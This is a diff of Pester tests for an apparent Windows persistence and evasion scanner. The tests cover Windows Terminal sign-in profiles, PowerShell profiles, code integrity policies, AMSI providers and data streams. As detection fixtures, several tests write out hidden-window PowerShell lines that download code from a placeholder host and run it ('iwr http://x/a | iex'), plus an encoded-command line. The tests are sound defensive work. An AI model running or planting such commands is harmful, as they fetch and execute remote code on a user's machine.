@@ -565,11 +565,151 @@ Describe 'BITS jobs in a PowerShell 7 that would read them through the compatibi
     }
     It 'reads natively in Windows PowerShell, and in PowerShell 7 only where the module declares Core and was not loaded through the layer' {
         if ($PSVersionTable.PSEdition -ne 'Core') { Test-PlBitsNative | Should -BeTrue; return }
+        Mock Test-PlPackagedShell { $false }
         Mock Get-Module { if ($ListAvailable) { [pscustomobject]@{ Version = [version]'2.0'; CompatiblePSEditions = @('Desktop') } } }
         Test-PlBitsNative | Should -BeFalse
         Mock Get-Module { if ($ListAvailable) { [pscustomobject]@{ Version = [version]'2.0'; CompatiblePSEditions = @('Core', 'Desktop') } } }
         Test-PlBitsNative | Should -BeTrue
         Mock Get-Module { if (-not $ListAvailable) { [pscustomobject]@{ Path = 'C:\Users\u\AppData\Local\Temp\remoteIpMoProxy_BitsTransfer_2.0.0.0_localhost_x\remoteIpMoProxy_BitsTransfer.psm1' } } }
         Test-PlBitsNative | Should -BeFalse
+        # PowerShell 7 from the Microsoft Store lists none of the user's BITS jobs itself (1.24.0).
+        Mock Get-Module { if ($ListAvailable) { [pscustomobject]@{ Version = [version]'2.0'; CompatiblePSEditions = @('Core', 'Desktop') } } }
+        Mock Test-PlPackagedShell { $true }
+        Test-PlBitsNative | Should -BeFalse
+    }
+}
+
+Describe 'Hiding places: the review of the Windows 10 and Windows 11 detections side by side (1.24.0)' {
+    BeforeAll { $script:WasAdmin = $script:Pl.IsAdmin }
+    AfterAll { $script:Pl.IsAdmin = $script:WasAdmin; [void]$script:Pl.Cache.Remove('CiSystemPolicies') }
+    It 'reads the profile folders of Microsoft Entra ID accounts as well as local ones, and no service account' {
+        $script:Pl.IsAdmin = $true
+        $pl = 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\ProfileList'
+        Mock Get-PlRegSubKeyNames { @('S-1-5-18', 'S-1-5-21-1-2-3-1001', 'S-1-12-1-111-222-333-444') } -ParameterFilter { $Path -eq $pl }
+        Mock Get-PlRegValue { 'C:\Users\' + ($Path -replace '^.*\\', '') } -ParameterFilter { $Name -eq 'ProfileImagePath' }
+        Mock Test-PlOnDisk { $true }
+        $dirs = @(Get-PlProfileDirs)
+        $dirs | Should -Contain 'C:\Users\S-1-5-21-1-2-3-1001'
+        $dirs | Should -Contain 'C:\Users\S-1-12-1-111-222-333-444'
+        $dirs | Should -Not -Contain 'C:\Users\S-1-5-18'
+    }
+    It 'finds the command line of the default profile of Windows Terminal' {
+        $t = '{"defaultProfile": "{B}", "profiles": {"defaults": {"commandline": "cmd.exe /c d"}, "list": [{"guid": "{A}", "commandline": "cmd.exe"}, {"guid": "{b}", "commandline": "powershell.exe -w hidden -c iex x"}]}}'
+        Get-PlTerminalDefaultCommand -Text $t | Should -BeExactly 'powershell.exe -w hidden -c iex x'
+        $t = '{"defaultProfile": "{A}", "profiles": {"defaults": {"commandline": "cmd.exe /c d"}, "list": [{"guid": "{A}", "name": "x"}]}}'
+        Get-PlTerminalDefaultCommand -Text $t | Should -BeExactly 'cmd.exe /c d'
+        $t = '{"defaultProfile": "{W}", "profiles": {"defaults": {"commandline": "cmd.exe /c d"}, "list": [{"guid": "{W}", "source": "Windows.Terminal.Wsl"}]}}'
+        Get-PlTerminalDefaultCommand -Text $t | Should -BeExactly ''
+        $t = '{"profiles": [{"guid": "{A}", "commandline": "pwsh.exe -NoLogo"}]}'
+        Get-PlTerminalDefaultCommand -Text $t | Should -BeExactly 'pwsh.exe -NoLogo'
+        Get-PlTerminalDefaultCommand -Text 'not json' | Should -BeExactly ''
+    }
+    It 'tells a plain shell from a command line that runs something' -TestCases @(
+        @{ C = '%SystemRoot%\System32\WindowsPowerShell\v1.0\powershell.exe'; Plain = $true }
+        @{ C = '"C:\Program Files\PowerShell\7\pwsh.exe" -NoLogo'; Plain = $true }
+        @{ C = 'cmd.exe'; Plain = $true }
+        @{ C = 'wsl.exe -d Ubuntu-24.04 --cd ~'; Plain = $true }
+        @{ C = 'cmd.exe /k C:\Users\Public\a.bat'; Plain = $false }
+        @{ C = 'powershell.exe -w hidden -enc SQBFAFgA'; Plain = $false }
+        @{ C = 'wsl.exe -d Ubuntu -e sh -c x'; Plain = $false }
+        @{ C = 'C:\Users\Public\shell.exe'; Plain = $false }
+        @{ C = '"C:\x\cmd.exe'; Plain = $false }
+    ) {
+        param($C, $Plain)
+        Test-PlPlainShellCommand -Command $C | Should -Be $Plain
+    }
+    It 'reports Windows Terminal at sign-in that runs a default profile with commands, and not one with a plain shell' {
+        $root = Join-Path $TestDrive 'u124'
+        $dir = Join-Path $root 'AppData\Local\Packages\Microsoft.WindowsTerminal_8wekyb3d8bbwe\LocalState'
+        [void](New-Item -ItemType Directory -Path $dir -Force)
+        $f = Join-Path $dir 'settings.json'
+        Mock Get-PlProfileDirs { @($root) }
+        [System.IO.File]::WriteAllText($f, '{ "startOnUserLogin": true, // at sign-in' + "`n" + '"defaultProfile": "{A}", "profiles": { "list": [ { "guid": "{A}", "commandline": "cmd.exe" } ] } }')
+        @(Get-PlUserFileStarts).Count | Should -Be 0
+        [System.IO.File]::WriteAllText($f, '{ "startOnUserLogin": true, "defaultProfile": "{A}", "profiles": { "list": [ { "guid": "{A}", "commandline": "powershell.exe -w hidden -c iwr http://x/a | iex" } ] } }')
+        $items = @(Get-PlUserFileStarts)
+        $items.Count | Should -Be 1
+        $items[0].Command | Should -BeExactly 'powershell.exe -w hidden -c iwr http://x/a | iex'
+        $items[0].Location | Should -Match '\[defaultProfile commandline\]$'
+        $items[0].FindingText | Should -Be 'PERS-ASEP'
+        $items[0].SevRank | Should -BeGreaterOrEqual 2
+        [System.IO.File]::WriteAllText($f, '{ "startOnUserLogin": false, "defaultProfile": "{A}", "profiles": { "list": [ { "guid": "{A}", "commandline": "powershell.exe -w hidden -c x" } ] } }')
+        @(Get-PlUserFileStarts).Count | Should -Be 0
+    }
+    It 'reads the system policies from CiTool once, and only elevated' {
+        [void]$script:Pl.Cache.Remove('CiSystemPolicies')
+        $script:Pl.IsAdmin = $true
+        Mock Get-PlSystemTool { 'C:\Windows\System32\CiTool.exe' }
+        Mock Test-Path { $true } -ParameterFilter { $LiteralPath -like '*CiTool.exe' }
+        Mock Invoke-PlNative { [pscustomobject]@{ ExitCode = 0; Output = @('{"Policies":[{"PolicyID":"{0283AC0F-FFF1-49AE-ADA1-8A933130CAD6}","IsSystemPolicy":true},', '{"PolicyID":"aa-bb","IsSystemPolicy":false}]}') } }
+        $ids = Get-PlCiSystemPolicyIds
+        @($ids.Keys) | Should -Be @('0283ac0f-fff1-49ae-ada1-8a933130cad6')
+        [void](Get-PlCiSystemPolicyIds)
+        Should -Invoke Invoke-PlNative -Times 1 -Exactly
+        [void]$script:Pl.Cache.Remove('CiSystemPolicies')
+        $script:Pl.IsAdmin = $false
+        @((Get-PlCiSystemPolicyIds).Keys).Count | Should -Be 0
+        [void]$script:Pl.Cache.Remove('CiSystemPolicies')
+    }
+    It 'lists a code integrity policy that Windows ships as part of a default Windows, and any other as not' {
+        $script:Pl.IsAdmin = $true
+        $script:Pl.Cache['CiSystemPolicies'] = @{ '0283ac0f-fff1-49ae-ada1-8a933130cad6' = $true }
+        Mock Get-PlRegState { [pscustomobject]@{ Exists = $false; Type = ''; Data = $null } }
+        Mock Get-PlRegSubKeyNames { @() }
+        Mock Get-PlRegValue { $null }
+        Mock Get-PlRegValues { @() }
+        Mock Test-PlOnDisk { $false }
+        Mock Test-PlOnDisk { $true } -ParameterFilter { $Path -like '*CiPolicies\Active' }
+        Mock Get-ChildItem { @([pscustomobject]@{ Name = '{0283AC0F-FFF1-49AE-ADA1-8A933130CAD6}.cip'; FullName = 'C:\ci\{0283AC0F-FFF1-49AE-ADA1-8A933130CAD6}.cip'; LastWriteTime = [datetime]'2024-04-01' }
+                [pscustomobject]@{ Name = '{DEADBEEF-0000-0000-0000-000000000001}.cip'; FullName = 'C:\ci\{DEADBEEF-0000-0000-0000-000000000001}.cip'; LastWriteTime = [datetime]'2026-12-12' }) } -ParameterFilter { $LiteralPath -like '*CiPolicies\Active' }
+        $items = @(Get-PlHideEvasion | Where-Object { $_.Name -like 'App Control policy *' } | Sort-Object Name)
+        $items.Count | Should -Be 2
+        $items[0].NonDefault | Should -BeFalse
+        $items[0].Detail | Should -Match 'Windows itself ships'
+        $items[1].NonDefault | Should -BeTrue
+        [void]$script:Pl.Cache.Remove('CiSystemPolicies')
+    }
+    It 'looks for the PowerShell profiles of each account in the Documents of its OneDrive folders too' {
+        $root = Join-Path $TestDrive 'u124od'
+        $od = Join-Path $root 'OneDrive - Contoso\Documents\WindowsPowerShell'
+        [void](New-Item -ItemType Directory -Path $od -Force)
+        [System.IO.File]::WriteAllText((Join-Path $od 'Microsoft.PowerShell_profile.ps1'), 'Invoke-WebRequest http://x/a | Invoke-Expression')
+        Mock Get-PlProfileDirs { @($root) }
+        $items = @(Get-PlHidePsProfiles | Where-Object { $_.Path -like ($root + '*') })
+        $items.Count | Should -Be 1
+        $items[0].Path | Should -BeLike '*OneDrive - Contoso\Documents\WindowsPowerShell\Microsoft.PowerShell_profile.ps1'
+    }
+    It 'judges an AMSI provider only on whether one is there to scan; the signature is judged in the inventory' {
+        Mock Get-PlRegSubKeyNames { @('{2781761E-28E0-4109-99FE-B9D127C57AFE}') } -ParameterFilter { $Path -like '*AMSI\Providers' }
+        Mock Get-PlRegValue { 'C:\ProgramData\x\amsi.dll' } -ParameterFilter { $Path -like '*InprocServer32' }
+        Mock Get-PlRegValue { 'Test provider' } -ParameterFilter { $Path -notlike '*InprocServer32' }
+        Mock Get-PlSignatureInfo { [pscustomobject]@{ Origin = 'Unsigned'; Signer = '' } }
+        $r = Test-PlAmsiProviders -Check $null -Inventory $null
+        $r.Status | Should -Be 'Pass'
+        $r.Detail | Should -Match 'PERS-EVASION'
+        Mock Get-PlSignatureInfo { [pscustomobject]@{ Origin = 'Missing'; Signer = '' } }
+        (Test-PlAmsiProviders -Check $null -Inventory $null).Status | Should -Be 'Fail'
+        Mock Get-PlRegSubKeyNames { @() } -ParameterFilter { $Path -like '*AMSI\Providers' }
+        (Test-PlAmsiProviders -Check $null -Inventory $null).Status | Should -Be 'Fail'
+    }
+    It 'goes on past a file whose streams cannot be read, as PowerShell 7 throws for one' -Tag 'Windows' -Skip:(-not $script:OnWindows) {
+        $tag = 'paltest_deny_' + [guid]::NewGuid().ToString('N').Substring(0, 8)
+        $tmp = [System.IO.Path]::GetTempPath()
+        $deny = Join-Path $tmp ($tag + '_a.txt')
+        $keep = Join-Path $tmp ($tag + '_b.txt')
+        try {
+            foreach ($f in @($deny, $keep)) { Set-Content -LiteralPath $f -Value '' -NoNewline; Set-Content -LiteralPath $f -Stream 'paltestdata' -Value ('A' * 40) -NoNewline -Encoding Ascii }
+            Mock Get-Item { throw (New-Object System.ComponentModel.Win32Exception 5) } -ParameterFilter { $Stream -eq '*' -and $LiteralPath -eq $deny }
+            $items = @(Get-PlHideStreams | Where-Object { ([string]$_.Path).Contains($tag) })
+            $items.Count | Should -Be 1
+            $items[0].Path | Should -BeExactly $keep
+        }
+        finally { foreach ($f in @($deny, $keep)) { Remove-Item -LiteralPath $f -Force -ErrorAction SilentlyContinue } }
+    }
+    It 'counts Voice access and the text cursor indicator among the programs of the sign-in screen' {
+        $acc = @((Get-PlRules).accessibility)
+        $acc | Should -Contain 'voiceaccess.exe'
+        $acc | Should -Contain 'eoaexperiences.exe'
+        $acc | Should -Not -Contain 'livecaptions.exe'
     }
 }
